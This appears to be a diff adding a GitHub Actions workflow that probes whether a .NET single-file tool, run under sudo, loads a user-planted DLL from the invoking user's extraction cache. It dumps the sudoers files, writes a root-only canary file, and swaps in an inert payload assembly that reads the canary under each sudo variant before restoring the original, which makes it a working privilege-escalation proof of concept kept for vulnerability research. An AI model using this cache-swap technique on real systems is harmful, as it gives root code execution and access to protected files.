@@ -1,0 +1,145 @@
+name: v5-e020 r1 single-file extraction probe
+run-name: v5-e020 r1 inert single-file extraction cache probe
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  linux-probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Sudo and identity environment
+        shell: bash
+        run: |
+          set -uo pipefail
+          echo "== runner =="
+          id; uname -a; echo "HOME=$HOME"; echo "TMPDIR=${TMPDIR-<unset>}"
+          echo "== sudo default =="
+          sudo -n sh -c 'echo "HOME=$HOME"; echo "uid=$(id -u) real=$(id -ru)"; echo "SUDO_USER=${SUDO_USER-}"; echo "TMPDIR=${TMPDIR-<unset>}"'
+          echo "== sudo -E =="
+          sudo -n -E sh -c 'echo "HOME=$HOME"' 2>&1 || echo "sudo -E rc=$?"
+          echo "== sudo -H =="
+          sudo -n -H sh -c 'echo "HOME=$HOME"' 2>&1 || echo "sudo -H rc=$?"
+          echo "== sudoers =="
+          sudo -n sh -c 'grep -v "^#" /etc/sudoers | grep -v "^$"; for f in /etc/sudoers.d/*; do echo "--- $f"; grep -v "^#" "$f" | grep -v "^$"; done' 2>&1 || true
+      - name: Download stock single-file tool and inspect extraction
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p /tmp/v5e020 && cd /tmp/v5e020
+          curl -sSL -o dotnet-trace https://aka.ms/dotnet-trace/linux-x64
+          chmod +x dotnet-trace
+          sha256sum dotnet-trace | tee sha256.txt
+          echo "== version as invoking user =="
+          COREHOST_TRACE=1 ./dotnet-trace --version > user-version.out 2> user-version.trace || true
+          cat user-version.out
+          echo "-- host trace lines --"
+          grep -aiE 'version|Reusing existing|Starting new extraction|extracted to' user-version.trace | head -30 || true
+          echo "== extracted layout =="
+          find "$HOME/.net" -maxdepth 3 -type d 2>/dev/null | sort || true
+          ext=$(find "$HOME/.net/dotnet-trace" -mindepth 1 -maxdepth 1 -type d | head -1)
+          echo "EXTRACT_DIR=$ext"
+          echo "EXTRACT_OWNER=$(stat -c '%u:%g %a' "$ext")"
+          echo "FILE_COUNT=$(find "$ext" -type f | wc -l)"
+          ls -la "$ext" | head -30
+          echo "== main entry files =="
+          ls -la "$ext/dotnet-trace.dll" "$ext/dotnet-trace.runtimeconfig.json" "$ext/dotnet-trace.deps.json"
+          echo "== plain sudo run (default env) =="
+          sudo -n env COREHOST_TRACE=1 ./dotnet-trace --version > root-version.out 2> root-version.trace || true
+          cat root-version.out
+          echo "-- root trace lines --"
+          grep -aiE 'Reusing existing|Starting new extraction|extracted to' root-version.trace | head -10 || true
+          echo "== root extraction dir =="
+          sudo -n find /root/.net -maxdepth 3 -type d 2>/dev/null | sort || true
+      - name: Planted entry assembly and measured arms
+        shell: bash
+        run: |
+          set -uo pipefail
+          cd /tmp/v5e020
+          ext=$(find "$HOME/.net/dotnet-trace" -mindepth 1 -maxdepth 1 -type d | head -1)
+          echo "EXTRACT_DIR=$ext"
+          sudo -n sh -c 'printf "v5e020-root-canary-%s\n" "$(date -u +%s)" > /root/v5e020-canary.txt; chmod 600 /root/v5e020-canary.txt'
+          echo "CANARY_USER_READ=$(cat /root/v5e020-canary.txt 2>/dev/null || echo DENIED)"
+          mkdir -p /tmp/v5e020/payload
+          cat > /tmp/v5e020/payload/payload.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net8.0</TargetFramework>
+              <AssemblyName>dotnet-trace</AssemblyName>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <Nullable>disable</Nullable>
+              <RollForward>Major</RollForward>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > /tmp/v5e020/payload/Program.cs <<'CS'
+          using System;
+          using System.IO;
+          using System.Runtime.InteropServices;
+
+          class Program
+          {
+              [DllImport("libc", EntryPoint = "geteuid")] static extern uint geteuid();
+              [DllImport("libc", EntryPoint = "getuid")] static extern uint getuid();
+
+              static int Main()
+              {
+                  string canary;
+                  try { canary = File.ReadAllText("/root/v5e020-canary.txt").Trim(); }
+                  catch (Exception e) { canary = "ERR:" + e.GetType().Name; }
+                  string line = $"V5E020-MARKER euid={geteuid()} uid={getuid()} canary={canary}";
+                  Console.WriteLine(line);
+                  try { File.WriteAllText("/tmp/v5e020-marker.txt", line + "\n"); }
+                  catch (Exception e) { Console.WriteLine("marker write failed: " + e.GetType().Name); }
+                  return 0;
+              }
+          }
+          CS
+          dotnet build /tmp/v5e020/payload/payload.csproj -c Release -o /tmp/v5e020/payload/out --nologo -v:q > build.log 2>&1
+          echo "BUILD_RC=$?"
+          tail -5 build.log
+          ls -la /tmp/v5e020/payload/out/dotnet-trace.dll
+          cp "$ext/dotnet-trace.dll" /tmp/v5e020/dotnet-trace.dll.orig
+          cp /tmp/v5e020/payload/out/dotnet-trace.dll "$ext/dotnet-trace.dll"
+          echo "== arm U: invoking user, no elevation =="
+          rm -f /tmp/v5e020-marker.txt
+          ./dotnet-trace --version > armU.out 2> armU.err
+          echo "ARM_U_RC=$?"
+          echo "ARM_U_OUT=$(tr '\n' ' ' < armU.out)"
+          echo "ARM_U_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          echo "== arm A: plain sudo (default) =="
+          rm -f /tmp/v5e020-marker.txt
+          sudo -n ./dotnet-trace --version > armA.out 2> armA.err
+          echo "ARM_A_RC=$?"
+          echo "ARM_A_OUT=$(tr '\n' ' ' < armA.out)"
+          echo "ARM_A_ERR=$(head -3 armA.err | tr '\n' ' ')"
+          echo "ARM_A_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          echo "== arm B: sudo with explicit user HOME (mechanism check) =="
+          rm -f /tmp/v5e020-marker.txt
+          sudo -n env HOME="$HOME" ./dotnet-trace --version > armB.out 2> armB.err
+          echo "ARM_B_RC=$?"
+          echo "ARM_B_OUT=$(tr '\n' ' ' < armB.out)"
+          echo "ARM_B_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          echo "== arm C: sudo -E =="
+          rm -f /tmp/v5e020-marker.txt
+          sudo -n -E ./dotnet-trace --version > armC.out 2> armC.err
+          echo "ARM_C_RC=$?"
+          echo "ARM_C_OUT=$(tr '\n' ' ' < armC.out)"
+          echo "ARM_C_ERR=$(head -3 armC.err | tr '\n' ' ')"
+          echo "ARM_C_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          echo "== arm H: sudo -H (repair: root HOME) =="
+          rm -f /tmp/v5e020-marker.txt
+          sudo -n -H ./dotnet-trace --version > armH.out 2> armH.err
+          echo "ARM_H_RC=$?"
+          echo "ARM_H_OUT=$(tr '\n' ' ' < armH.out)"
+          echo "ARM_H_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          echo "== restore and benign control =="
+          cp /tmp/v5e020/dotnet-trace.dll.orig "$ext/dotnet-trace.dll"
+          rm -f /tmp/v5e020-marker.txt
+          ./dotnet-trace --version > benign.out 2>&1
+          echo "BENIGN_OUT=$(tr '\n' ' ' < benign.out)"
+          echo "BENIGN_MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
